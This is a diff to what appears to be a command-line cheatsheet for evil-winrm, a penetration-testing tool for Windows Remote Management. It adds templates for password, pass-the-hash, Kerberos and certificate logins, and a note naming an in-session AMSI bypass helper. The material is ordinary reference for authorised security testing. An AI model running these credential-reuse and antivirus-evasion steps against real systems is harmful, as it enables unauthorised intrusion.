@@ -1,8 +1,31 @@
-% Evil-WinRM
+% evil-winrm, winrm
+@ vars-common
 
-;$ ip: $ip
-;$ username: ''
-;$ password:  ''
+# evil-winrm: connect with password
+evil-winrm -i <ip> -u '<user>' -p '<password>'
 
-# Connect to WinRM with Username/Password
-docker run --rm -tiv $PWD:/data --name evil-winrm oscarakaelvis/evil-winrm -i <ip> -u '<username>' -p '<password>'
+# evil-winrm: connect with NT hash
+evil-winrm -i <ip> -u '<user>' -H '<hash>'
+
+# evil-winrm: connect over SSL (5986)
+evil-winrm -i <ip> -u '<user>' -p '<password>' -S
+
+# evil-winrm: connect with Kerberos (needs KRB5CCNAME + krb5.conf, use FQDN)
+evil-winrm -i <host_fqdn> -r <domain>
+
+# evil-winrm: connect with certificate + key
+evil-winrm -i <ip> -S -c <cert_file> -k <key_file>
+
+# evil-winrm: load local PowerShell scripts and binaries dirs
+evil-winrm -i <ip> -u '<user>' -p '<password>' -s ./ps1 -e ./exe
+
+# evil-winrm: pass-the-hash over SSL, log the session to a file
+evil-winrm -i <ip> -u '<user>' -H '<hash>' -S --log
+
+# evil-winrm: non-default WinRM port
+evil-winrm -i <ip> -u '<user>' -p '<password>' --port <port>
+
+# evil-winrm: via docker (if not installed)
+docker run --rm -tiv $PWD:/data --name evil-winrm oscarakaelvis/evil-winrm -i <ip> -u '<user>' -p '<password>'
+
+; In-session helpers: upload <file>, download <file>, menu, services, Bypass-4MSI
